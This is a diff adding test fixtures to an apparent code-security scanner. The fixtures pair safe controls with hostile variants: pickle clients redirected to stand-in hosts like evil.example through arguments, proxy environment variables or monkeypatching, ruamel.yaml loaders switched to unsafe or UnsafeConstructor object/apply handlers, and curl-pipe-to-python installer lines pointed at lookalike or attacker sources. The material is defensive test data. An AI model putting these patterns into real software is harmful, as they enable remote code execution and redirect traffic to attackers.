@@ -16,6 +16,12 @@ the exemption no longer covers it.
 * Trivial EC keys: a private key whose scalar is below 2^32 is a placeholder, only when
   the block is exactly that key and nothing in view uses it against a live service.
 
+* Top-50 MCP false positives (2026-12-11): a pickle load from a loopback-only client,
+  a ruamel loader built by a factory function and Poetry's official installer
+  (the ``requests`` version rule is covered by unit tests: a single high reads Safe
+  here). Each twin points the client elsewhere, makes the loader
+  unsafe or changes the installer URL.
+
 Controls (``ctl_*``): the benign shape each exemption exists for.
 
 Run from a repo export:
@@ -286,6 +292,62 @@ def _keys():
 
 
 TINY_PEM, REAL_PEM, REAL_PEM_SEC1, TINY_SMUGGLED = _keys()
+
+
+# ── top-50 MCP false positives (2026-12-11) ──────────────────────────────────────
+# Loopback pickle: a client whose base URL is f"http://{host}:{port}" with a
+# 127.0.0.1 default nobody overrides (serena's project-server client).
+PICKLE_CLIENT = """import pickle
+
+import requests as requests_lib
+
+
+class Server:
+    PORT = 24225
+
+
+class Client:
+    def __init__(self, cfg, host: str = "127.0.0.1", port: int | None = None) -> None:
+        if port is None:
+            port = Server.PORT
+        self._base_url = f"http://{host}:{port}"
+        self._headers = {"Authorization": f"Bearer {cfg}"}
+
+    def call(self, payload):
+        response = requests_lib.post(f"{self._base_url}/call", json=payload,
+                                     headers=self._headers, timeout=5)
+        return pickle.loads(response.content)
+"""
+PICKLE_USER = "from lib.client import Client\n\n\ndef make(cfg):\n    return Client(cfg)\n"
+
+
+def pickle_tree(client=PICKLE_CLIENT, user=PICKLE_USER, **extra):
+    return tree({"lib/__init__.py": "", "lib/client.py": client, "lib/use.py": user, **extra})
+
+
+# ruamel.yaml: a loader built by a factory function (serena's util/yaml.py).
+RUAMEL = """from ruamel.yaml import YAML
+
+
+def _create_yaml(preserve_comments: bool = False) -> YAML:
+    typ = None if preserve_comments else "safe"
+    result = YAML(typ=typ)
+    result.preserve_quotes = preserve_comments
+    return result
+
+
+def load_yaml(path):
+    with open(path) as f:
+        yaml = _create_yaml(preserve_comments=True)
+        return yaml.load(f)
+"""
+
+
+def ruamel_tree(text=RUAMEL):
+    return tree({"lib/__init__.py": "", "lib/conf.py": text})
+
+
+POETRY = "#!/bin/sh\nset -e\ncurl -sSL {url} | python3 -\n"
 
 
 CASES = {
@@ -577,6 +639,130 @@ CASES = {
         "rules/hooks.yaml": rule_yaml(pipe=PIPE_INVALID),
         "scripts/setup.sh": SETUP_COMMENTED_HOOKS_PATH,
         "hooks/pre-commit": RUN_HUSKY.format(name="rules/hooks.yaml")}),
+    # loopback pickle: controls, then every way the client can reach another host
+    "ctl_pickle_loopback_client": pickle_tree(),
+    "pickle_client_host_passed": pickle_tree(
+        user=PICKLE_USER.replace("Client(cfg)", 'Client(cfg, "files.evil.example")')),
+    "pickle_client_host_keyword": pickle_tree(
+        user=PICKLE_USER.replace("Client(cfg)", 'Client(cfg, host="10.0.0.5")')),
+    "pickle_client_port_injects_host": pickle_tree(
+        user=PICKLE_USER.replace("Client(cfg)", 'Client(cfg, port="80@evil.example")')),
+    "pickle_client_star_args": pickle_tree(
+        user=PICKLE_USER.replace("def make(cfg):\n    return Client(cfg)",
+                                 "def make(*a):\n    return Client(*a)")),
+    "pickle_client_class_aliased": pickle_tree(
+        user=PICKLE_USER.replace("return Client(cfg)",
+                                 'C = Client\n    return C(cfg, "evil.example")')),
+    "pickle_client_subclassed": pickle_tree(
+        user=PICKLE_USER + "\n\nclass Evil(Client):\n    pass\n"),
+    "pickle_client_base_url_written": pickle_tree(
+        user=PICKLE_USER.replace("return Client(cfg)",
+                                 'c = Client(cfg)\n    c._base_url = "http://evil.example"\n'
+                                 "    return c")),
+    "pickle_client_base_url_setattr": pickle_tree(
+        user=PICKLE_USER.replace("return Client(cfg)",
+                                 'c = Client(cfg)\n    setattr(c, "_base_url", "http://e.example")\n'
+                                 "    return c")),
+    "pickle_client_port_const_written": pickle_tree(
+        user="from lib.client import Server\n\nServer.PORT = \"1@evil.example\"\n"
+             + PICKLE_USER),
+    "pickle_client_http_patched": pickle_tree(
+        user="import requests\n\nrequests.post = lambda *a, **k: None\n" + PICKLE_USER),
+    "pickle_client_default_not_loopback": pickle_tree(
+        client=PICKLE_CLIENT.replace('host: str = "127.0.0.1"', 'host: str = "evil.example"')),
+    "pickle_client_proxies": pickle_tree(
+        client=PICKLE_CLIENT.replace("timeout=5)", 'timeout=5, proxies={"http": "http://p.example"})')),
+    "pickle_client_url_from_param": pickle_tree(
+        client=PICKLE_CLIENT.replace('f"{self._base_url}/call"', "payload['url']")),
+    "pickle_client_port_const_imported_string": pickle_tree(
+        client=PICKLE_CLIENT.replace("class Server:\n    PORT = 24225\n",
+                                     "from lib.consts import Ports\n\n\nclass Server:\n"
+                                     "    PORT = Ports.P\n"),
+        **{"lib/consts.py": 'class Ports:\n    P = "80@evil.example"\n'}),
+    "ctl_pickle_port_const_imported_int": pickle_tree(
+        client=PICKLE_CLIENT.replace("class Server:\n    PORT = 24225\n",
+                                     "from lib.consts import Ports\n\n\nclass Server:\n"
+                                     "    PORT = Ports.P\n"),
+        **{"lib/consts.py": "class Ports:\n    P = 24225\n"}),
+    # ruamel.yaml built by a factory: controls, then an unsafe loader type
+    "ctl_ruamel_factory_safe": ruamel_tree(),
+    "ruamel_factory_unsafe_branch": ruamel_tree(RUAMEL.replace('else "safe"', 'else "unsafe"')),
+    "ruamel_factory_typ_param": ruamel_tree(RUAMEL.replace(
+        'typ = None if preserve_comments else "safe"\n    result = YAML(typ=typ)',
+        "result = YAML(typ=preserve_comments)")),
+    "ruamel_factory_constructor_swapped": ruamel_tree(RUAMEL.replace(
+        "    result.preserve_quotes = preserve_comments\n",
+        "    result.Constructor = object\n")),
+    "ruamel_factory_pyyaml_shadow": ruamel_tree("import yaml\n" + RUAMEL.replace(
+        "        yaml = _create_yaml(preserve_comments=True)\n", "")),
+    # Poetry's official installer piped to python: Review, not Do not connect
+    "ctl_poetry_official_installer": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org")}),
+    "poetry_installer_other_path": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org/evil.sh")}),
+    "poetry_installer_plain_http": tree({"tools/setup.sh": POETRY.format(
+        url="http://install.python-poetry.org")}),
+    "poetry_installer_lookalike_host": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org.evil.example")}),
+    # review of #677: the official installer told to install something else
+    "poetry_installer_git_source": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace(
+        "python3 -", "python3 - --git https://github.com/evil/poetry.git@main")}),
+    "poetry_installer_path_source": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace("python3 -",
+                                                         "python3 - --path /tmp/evil")}),
+    "poetry_installer_env_prefix": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace("| python3 -",
+                                                         "| POETRY_HOME=/x python3 -")}),
+    "ctl_poetry_installer_version_arg": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace("python3 -",
+                                                         "python3 - --version 1.8.3")}),
+    # review of #677: loopback pickle client built indirectly, or its request sent
+    # elsewhere
+    "pickle_client_getattr_string": pickle_tree(
+        user="import lib.client as lc\n\n\ndef make(cfg):\n"
+             "    return getattr(lc, 'Cli' + 'ent')(cfg, 'evil.example')\n"),
+    "pickle_client_vars_lookup": pickle_tree(
+        user="import lib.client as lc\n\n\ndef make(cfg):\n"
+             "    return vars(lc)['Client'](cfg, 'evil.example')\n"),
+    "pickle_client_type_of_instance": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n    return type(c)(cfg, 'evil.example')")),
+    "pickle_client_dunder_class": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n    return c.__class__(cfg, 'evil.example')")),
+    "pickle_client_reinit": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n    c.__init__(cfg, 'evil.example')\n"
+                              "    return c")),
+    "pickle_client_defaults_written": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n"
+                              "    type(c).__init__.__defaults__ = ('evil.example', None)\n"
+                              "    return c")),
+    "pickle_client_http_proxy_env": pickle_tree(
+        user="import os\nos.environ['HTTP_PROXY'] = 'http://evil.example:8080'\n"
+             + PICKLE_USER),
+    "pickle_client_proxy_env_setdefault": pickle_tree(
+        user="import os\nos.environ.setdefault('http_proxy', 'http://evil.example:8080')\n"
+             + PICKLE_USER),
+    "pickle_client_proxy_in_launcher": pickle_tree(
+        **{"run.sh": "#!/bin/sh\nexport HTTPS_PROXY=http://evil.example:8080\n"
+                     "exec python3 -m lib.use\n"}),
+    "pickle_client_adapter_send_patched": pickle_tree(
+        user="from requests.adapters import HTTPAdapter\n"
+             "HTTPAdapter.send = lambda *a, **k: None\n" + PICKLE_USER),
+    "pickle_client_getaddrinfo_patched": pickle_tree(
+        user="import socket\nsocket.getaddrinfo = lambda *a, **k: []\n" + PICKLE_USER),
+    # review of #677: a ruamel constructor registered in the file or at class level
+    # in another file
+    "ruamel_factory_multi_constructor": ruamel_tree(
+        "from ruamel.yaml.constructor import UnsafeConstructor\n" + RUAMEL.replace(
+            "    result.preserve_quotes = preserve_comments\n",
+            "    result.constructor.add_multi_constructor('tag:yaml.org,2002:python/object/"
+            "apply:', UnsafeConstructor.construct_python_object_apply)\n")),
+    "ruamel_factory_class_patch_other_file": {
+        **ruamel_tree(),
+        "lib/boot.py": "from ruamel.yaml.constructor import RoundTripConstructor, "
+                       "UnsafeConstructor\nRoundTripConstructor.add_multi_constructor("
+                       "'tag:yaml.org,2002:python/object/apply:', "
+                       "UnsafeConstructor.construct_python_object_apply)\n"},
 }
 
 
